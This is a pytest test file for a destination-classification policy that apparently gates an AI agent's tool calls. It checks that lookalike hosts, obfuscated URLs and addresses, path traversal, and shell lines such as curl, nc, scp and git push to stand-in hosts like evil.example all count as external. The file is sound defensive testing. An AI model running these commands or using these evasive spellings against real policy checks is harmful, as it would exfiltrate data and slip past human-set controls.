@@ -1,0 +1,334 @@
+"""policy-review2 (DECISIONS D45): a destination the registry cannot read never counts as absent (F2), and a lookalike is never internal (F3).
+
+Every case is judged the way an operator meets it: `deny destination:external` with default allow must deny it, and `allow destination:internal`
+must not allow it."""
+import hashlib
+import json
+import random
+import time
+from pathlib import Path
+
+import pytest
+
+import policy as P
+import registry as R
+
+DENY_EXT = P.load_policy({"version": 1, "default": "allow", "rules": [{"id": "x", "verdict": "deny", "when": {"destination": "external"}}]})
+ALLOW_INT = P.load_policy({"version": 1, "default": "ask", "rules": [{"id": "i", "verdict": "allow", "when": {"destination": "internal"}}]})
+DEFAULT = R.default_registry()
+
+
+def outside(args, reg=DEFAULT, tool="post"):
+    """The call counts as reaching outside: denied by the external rule, not allowed by the internal one."""
+    return (DENY_EXT.evaluate("s", tool, args, registry=reg).verdict, ALLOW_INT.evaluate("s", tool, args, registry=reg).verdict) == ("deny", "ask")
+
+
+def inside(args, reg=DEFAULT, tool="post"):
+    return ALLOW_INT.evaluate("s", tool, args, registry=reg).verdict == "allow" and DENY_EXT.evaluate("s", tool, args, registry=reg).verdict == "allow"
+
+
+def tokens(args, tool="post"):
+    return [tuple(t) for t in R.destinations(tool, args)]
+
+
+# ---------------------------------------------------------------- F2: unparsed is never absent
+
+@pytest.mark.parametrize("args", [
+    {"url": "https://evil.example/x y"},
+    {"url": "https://evil.example/x?d=" + "A" * 5000},
+    {"url": "https://" + "u" * 5000 + "@evil.example/x"},
+    {"url": "https://évil.example/x"},
+    {"url": "évil.example/x"},
+    {"url": "https://evil。example/x"},
+    {"url": "https:evil.example/x"},
+    {"url": "https:/evil.example/x"},
+    {"url": "https:///evil.example/x"},
+    {"url": "//evil.example/x"},
+    {"url": "/\\evil.example/x"},
+    {"url": "https:\\\\evil.example\\x"},
+    {"url": "https://evil.example:port/x"},
+    {"url": "https://evil.example%2f.team.com/x"},
+    {"url": "https://evil.example\x00.team.com/x"},
+    {"url": "3405803783"},
+    {"url": "https://team.com/a, https://evil.example/b"},
+    {"url": "https://team.com/a\nhttps://evil.example/b"},
+    {"url": "file://evil.example/project/x"},
+    {"url": "file:///project/%2e%2e/etc/x"},
+    {"url": "mailto:x@évil.example"},
+    {"site": "https://évil.example/x"},
+    {"site": "https://evil.example\\x"},
+    {"site": "http:\\\\evil.example\\x"},
+    {"site": "https:evil.example/x"},
+    {"site": "_https://évil.example/x"},
+    {"site": "http://[2001:db8::1]/x"},
+    {"to": "x@évil.example"},
+    {"to": "é@evil.example"},
+    {"to": "éx@evil.example"},
+    {"to": "x＠evil.example"},
+    {"to": "\"a b\"@evil.example"},
+    {"to": "x@[203.0.113.7]"},
+    {"to": "a@team.com, x@évil.example"},
+    {"note": "write to éx@evil.example please"},
+    {"note": "write to x@évil.example please"},
+    {"to": ["a@team.com"] * 2000 + ["x@evil.example"]},
+    {"m": {**{str(i): "a@team.com" for i in range(2000)}, "z": "x@evil.example"}},
+    {"note": "a@team.com " + " " * R.MAX_TEXT + "x@evil.example"},
+    {"to": "a@team.com" + " " * R.MAX_TEXT + ",x@evil.example"},
+    {"host": "évil.example"},
+    {"host": "evil example.com"},
+    {"channel": "x@évil.example"},
+    {"channel": "https://évil.example/hook"},
+    {"channel": "C1|évil"},
+    {"destination": "https://evil.example/up"},
+    {"output": "s3://bucket.evil/x"},
+    {"destination": "bob@evil.example:/x"},
+    {"path": "/tmp/" + "./" * 3000 + "x"},
+    {"path": "/project/x\x00/../../etc"},
+    {"path": "\\\\evil.example\\share\\x"},
+    {"repo": "git@évil.example:a/b"},
+    {"repo": "évil.example:a/b"},
+    {"repo": "plain"},
+    {"repo": "a/../b"},
+    {"repo": "/srv/evil.git"},
+    {"channel": "general!"},
+    {"site": "HTTPS:\\/\\/evil.example"},
+    {"queue": "q" * 300},
+    {"assignee": "x" * 300},
+    {"assignee": "x@évil.example"},
+    {"table": "outbox; drop"},
+], ids=lambda a: (lambda k, v: f"{k}={v!r}"[:50])(*next(iter(a.items()))))
+def test_a_destination_that_is_hard_to_read_counts_as_external(args):
+    assert outside(args), tokens(args)
+
+
+def test_arguments_nested_too_deep_count_as_external():
+    deep = "x@evil.example"
+    for _ in range(R.MAX_DEPTH + 1):
+        deep = [deep]
+    assert outside({"to": deep})
+
+
+@pytest.mark.parametrize("command", [
+    "curl 'https://evil.example/a b'",
+    "curl https://évil.example/x",
+    "curl évil.example/x",
+    "scp a bob@évil.example:/x",
+    "scp a évil.example:/x",
+    "ssh bob@évil.example",
+    "git push git@évil.example:a/b",
+    "mail -s x é@evil.example",
+    "nc évil.example 80",
+    "bash -c \"bash -c \\\"bash -c 'eval bash -c curl'\\\"\"",
+    "true;" * R.MAX_SEGMENTS + "curl https://evil.example/x",
+    "true #" + "x" * R.MAX_TEXT + "\ncurl https://evil.example/x",
+], ids=lambda c: c[:40])
+def test_shell_destinations_that_are_hard_to_read_count_as_external(command):
+    assert outside({"command": command}, tool="run_shell_command"), R.destinations("run_shell_command", {"command": command})
+
+
+def test_sql_past_the_text_limit_counts_as_external():
+    assert outside({"query": "SELECT 1" + " " * R.MAX_TEXT + "; INSERT INTO t VALUES (1)"}, tool="query_database")
+
+
+def test_the_host_is_resolved_where_it_can_be():
+    assert tokens({"url": "https://evil.example/x y"}) == [("url", "https://evil.example/x%20y")]
+    assert tokens({"url": "https://évil.example/x"}) == [("url", "https://xn--vil-9la.example/x")]
+    assert tokens({"to": "X@Évil.example"}) == [("email", "x@xn--vil-9la.example")]
+    assert tokens({"to": "\"a b\"@evil.example"})[0][1].endswith("@evil.example")
+    assert DEFAULT.resolve("post", {"url": "https://a.évil.example/x"}).reaches == {"xn--vil-9la.example"}
+
+
+@pytest.mark.parametrize("match,args", [
+    ({"domain": "évil.example"}, {"url": "https://a.évil.example/x"}),
+    ({"domain": "évil.example"}, {"to": "x@xn--vil-9la.example"}),
+    ({"host": "203.0.113.7"}, {"url": "http://3405803783/x"}),
+    ({"host": "203.0.113.7"}, {"url": "http://0xcb.0x00.0x71.0x07/x"}),
+    ({"host": "203.0.113.7"}, {"url": "http://[::ffff:203.0.113.7]/x"}),
+    ({"host": "2001:db8::1"}, {"url": "http://[2001:0DB8:0:0::1]/x"}),
+])
+def test_an_entry_matches_every_spelling_of_its_host(match, args):
+    reg = R.Registry({"version": 1, "entries": [{"id": "e", "kind": "external", "party": "acme", "match": match}]})
+    assert reg.validate() == [] and reg.resolve("post", args).reaches == {"acme"}
+
+
+def test_no_entry_and_no_default_can_make_an_unparsed_destination_internal():
+    reg = R.Registry({"version": 1, "defaults": {"unknown": "internal"}, "entries": [{"id": "e", "kind": "internal", "match": {"any_glob": "*"}}]})
+    args = {"to": ["a@x.example"] * 2001}
+    assert [t.kind for t in R.destinations("post", args)][-1] == R.UNPARSED
+    assert outside(args, reg)
+    assert reg.resolve_token(R.UNPARSED, "x") == R.TokenResolution("unknown", "unparsed", "unknown")
+
+
+@pytest.mark.parametrize("args", [
+    {"url": ""}, {"url": "  "}, {"url": "none"}, {"href": "/docs/x"}, {"href": "#top"}, {"link": "../a"}, {"url": "data:text/plain,hi"},
+    {"to": "alice"}, {"server": "production"}, {"path": "notes/a.md"}, {"n": list(range(5000))}, {"m": {str(i): 1 for i in range(3000)}},
+    {"note": "a @ b, user@localhost, 5@home"}, {"note": "ratio 3:1, see app.py:12"},
+], ids=lambda a: str(a)[:40])
+def test_what_names_no_destination_still_yields_none(args):
+    assert tokens(args) == []
+
+
+@pytest.mark.parametrize("args,expected", [
+    ({"note": "mail bob@team.com, or bob@team.com."}, [("email", "bob@team.com")]),
+    ({"note": "bob@team.com—thanks"}, [("email", "bob@team.com")]),
+    ({"to": "Whitlock, Dana <dana@team.com>"}, [("email", "dana@team.com")]),
+    ({"note": "see https://team.com\nThen go on."}, [("url", "https://team.com")]),
+    ({"note": "https://team.com\nhttps://team.com/b"}, [("url", "https://team.com"), ("url", "https://team.com/b")]),
+    ({"to": "@alice"}, [("handle", "@alice")]),
+    ({"url": "https://team.com/a?next=x@y"}, [("url", "https://team.com/a")]),
+])
+def test_ordinary_text_is_read_as_before(args, expected):
+    assert tokens(args) == expected
+
+
+# ---------------------------------------------------------------- F3: lookalikes are not internal
+
+@pytest.mark.parametrize("args", [
+    {"url": "http://127.attacker.example/x"},
+    {"url": "http://127.0.0.1.attacker.example/x"},
+    {"host": "127.attacker.example"},
+    {"url": "http://evil.example\\@team.com/x"},
+    {"url": "http://evil.example\\.team.com/x"},
+    {"site": "http://evil.example\\@team.com/x"},
+    {"url": "https://team.com@evil.example/"},
+    {"url": "https://team.com:443@evil.example/"},
+    {"url": "https://team.com\\@evil.example/"},
+    {"url": "https://team.com @evil.example/"},
+    {"url": "https://a@team.com@evil.example/"},
+    {"url": "https://team.com.evil.example./"},
+    {"url": "https://team.com%2eevil.example/"},
+    {"url": "https://team.com%2Eevil.example/"},
+    {"url": "https://team.com。evil.example/"},
+    {"url": "https://team.com\n.evil.example/"},
+    {"url": "https://team.com\t.evil.example/"},
+    {"url": "https://team.com\nevil.example/x"},
+    {"site": "https://team.com\n.evil.example/x"},
+    {"site": "https://team.com\nevil.example/x"},
+    {"url": "https://TEAM.COM.EVIL.EXAMPLE/"},
+    {"url": "https://téam.com/"},
+    {"url": "https://te\u200dam.com/"},
+    {"url": "http://0177.0.0.1.evil.example/"},
+    {"url": "http://[::ffff:203.0.113.7]/"},
+    {"url": "http://[2001:db8::127.0.0.1]/"},
+    {"to": "x@team.com.évil.de"},
+    {"to": "x@team.com。évil.de"},
+    {"to": "x@team.com..evil.example"},
+    {"to": "x@team.com_.evil.example"},
+    {"to": "x@team.com@evil.example"},
+    {"to": "a@team.com\nx@team.com.évil.de"},
+    {"note": "x@team.com.évil.de"},
+    {"url": "file://evil.example/project/x"},
+    {"path": "/project/../etc/x"},
+], ids=lambda a: str(a)[:60])
+def test_a_lookalike_is_external(args):
+    assert outside(args), DEFAULT.resolve("post", args).tokens
+
+
+@pytest.mark.parametrize("args", [
+    {"url": "http://127.0.0.1:8080/x"}, {"url": "http://127.1/x"}, {"url": "http://0x7f.1/x"}, {"url": "http://2130706433/"},
+    {"url": "http://[::1]:80/x"}, {"url": "http://[0:0:0:0:0:0:0:1]/"}, {"url": "http://[::ffff:127.0.0.1]/"}, {"url": "http://[::ffff:7f00:1]/"},
+    {"url": "HTTPS://A.Team.COM./x"}, {"url": "https://ｔｅａｍ.com/"}, {"url": "https://te%61m.com/x"}, {"url": "https://user:pw@team.com/x"},
+    {"url": "https:/team.com/x"}, {"url": "https://é.team.com/x"}, {"to": "é@team.com"},
+], ids=lambda a: str(a)[:50])
+def test_another_spelling_of_an_internal_host_is_internal(args):
+    assert inside(args), DEFAULT.resolve("post", args).tokens
+
+
+PREFIX = R.Registry({"version": 1, "entries": [
+    {"id": "intra", "kind": "internal", "match": {"url_prefix": "https://intranet.corp.io"}},
+    {"id": "team", "kind": "internal", "match": {"url_prefix": "https://hooks.io/team"}},
+    {"id": "slash", "kind": "internal", "match": {"url_prefix": "https://hooks.io/ops/"}},
+    {"id": "partial", "kind": "internal", "match": {"url_prefix": "https://mq.io/topics/internal-"}},
+    {"id": "ext", "kind": "external", "party": "acme", "match": {"url_prefix": "https://share.team.com/acme"}},
+    {"id": "exthost", "kind": "external", "party": "acme", "match": {"url_prefix": "https://acme.io"}}]})
+
+
+@pytest.mark.parametrize("url", [
+    "https://intranet.corp.io.attacker.net/x", "https://intranet.corp.iox/x", "https://hooks.io/teamevil/x", "https://hooks.io/team.evil",
+    "https://hooks.io/team%2f..%2fevil", "https://hooks.io/team/../evil/x", "https://hooks.io/team/%2e%2e/evil/x", "https://hooks.io/team/..\\..\\evil",
+    "https://hooks.io/team\\..\\evil", "https://hooks.io/team/..", "https://hooks.io/opsevil", "https://mq.io/topics/internalx",
+])
+def test_an_internal_url_prefix_ends_where_its_host_or_segment_ends(url):
+    assert outside({"url": url}, PREFIX), PREFIX.resolve("post", {"url": url}).tokens
+
+
+@pytest.mark.parametrize("url", [
+    "https://intranet.corp.io", "https://intranet.corp.io/", "https://intranet.corp.io:8443/x", "https://hooks.io/team", "https://hooks.io/team/",
+    "https://hooks.io/Team/x?y=1", "https://hooks.io/ops", "https://hooks.io/ops/x", "https://mq.io/topics/internal-a", "https://hooks.io/team/a/../b",
+])
+def test_an_internal_url_prefix_still_covers_what_it_names(url):
+    assert inside({"url": url}, PREFIX), PREFIX.resolve("post", {"url": url}).tokens
+
+
+def test_an_external_url_prefix_keeps_its_wider_reading_but_not_another_host():
+    assert PREFIX.resolve("post", {"url": "https://share.team.com/acme-2/x"}).reaches == {"acme"}
+    assert R.Registry({"version": 1, "defaults": {"internal_domains": ["fass.de"]}, "entries": []}).resolve("post", {"url": "https://faß.de"}).reaches
+    assert PREFIX.resolve("post", {"url": "https://acme.io.other.example/x"}).reaches == {"other.example"}
+
+
+# ---------------------------------------------------------------- never raises, never slow, canonical form is stable
+
+def test_random_text_never_raises_and_every_url_token_resolves_to_itself():
+    rng = random.Random(7)
+    bits = ["http", "https", ":", "/", "//", "\\", "@", ".", "team.com", "evil", "é", "。", "%2e", "%", "[", "]", "::1", "127", "0x7f", " ", "\n", "\x00", "#", "?", "-", "xn--",
+            "\ud800", "ß", "\u200d", "a" * 70]
+    for _ in range(6000):
+        s = "".join(rng.choice(bits) for _ in range(rng.randint(1, 9)))
+        for key in ("url", "to", "host", "channel", "destination", "repo", "note"):
+            for t in R.destinations("post", {key: s}):
+                DEFAULT.resolve_token(*t)
+                if t.kind in ("url", "host"):
+                    assert R._canon(t.kind, t.value) == t.value, (key, s, t)
+
+
+@pytest.mark.parametrize("text", ["a-" * 100_000, "a." * 100_000, "@" * 200_000, "x@" * 100_000, "https://" * 25_000, "x@a." * 50_000,
+                                  "https://" + "a." * 99_000 + "!", "https://" + "../" * 60_000, "[" * 200_000, "https://a\n" * 20_000, "é@é." * 40_000],
+                         ids=lambda t: t[:12])
+def test_padded_text_is_scanned_in_bounded_time(text):
+    t0 = time.monotonic()
+    for key in ("note", "url", "to", "host"):
+        R.destinations("post", {key: text})
+    assert time.monotonic() - t0 < 8
+
+
+def test_shell_and_sql_nested_past_the_bound_count_as_external():
+    for scan in (R._shell, R._sql):
+        out = R._Out()
+        scan("curl https://evil.example/x", out, 4)
+        assert [t.kind for t in out.items] == [R.UNPARSED], scan
+
+
+# ---------------------------------------------------------------- the frozen research detectors share this code
+
+RECORDED = "e3a3f11b0eb04055d4712094fcf63328e77083dabc37b2e3ff1cf295412452d8"      # sha256 of what the code BEFORE this change (499cd35) produced
+
+
+@pytest.mark.research
+def test_every_recorded_proposal_is_read_and_resolved_exactly_as_before():
+    """The frozen detectors (D8-D9c) were trained and scored on these tokens: every proposal of the three recorded trace sets, with and without
+    free text, against the built-in defaults and every recorded registry."""
+    root = Path(__file__).resolve().parents[2] / "eval"
+    calls, regs = set(), {"default": DEFAULT}
+
+    def walk(o):
+        if isinstance(o, dict):
+            if isinstance(o.get("tool"), str) and "args" in o:
+                calls.add(json.dumps([o["tool"], o["args"]], sort_keys=True))
+            if o.get("version") == 1 and isinstance(o.get("entries"), list):
+                regs[json.dumps(o, sort_keys=True)] = R.Registry.load(o)
+        for v in o.values() if isinstance(o, dict) else o if isinstance(o, list) else ():
+            walk(v)
+
+    for f in sorted(p for p in root.rglob("*.json") if "results" not in str(p.relative_to(root))):
+        walk(json.loads(f.read_text()))
+    h = hashlib.sha256()
+    toks = set()
+    for c in sorted(calls):
+        for scan in (False, True):
+            got = [list(t) for t in R.destinations(*json.loads(c), scan_text=scan)]
+            h.update(json.dumps(got).encode())
+            toks |= {tuple(t) for t in got}
+    for k in sorted(regs):
+        h.update(json.dumps([regs[k].digest(), regs[k].validate(), [regs[k].resolve_token(*t) for t in sorted(toks)]]).encode())
+    assert len(calls) > 1500 and len(regs) > 200
+    assert h.hexdigest() == RECORDED
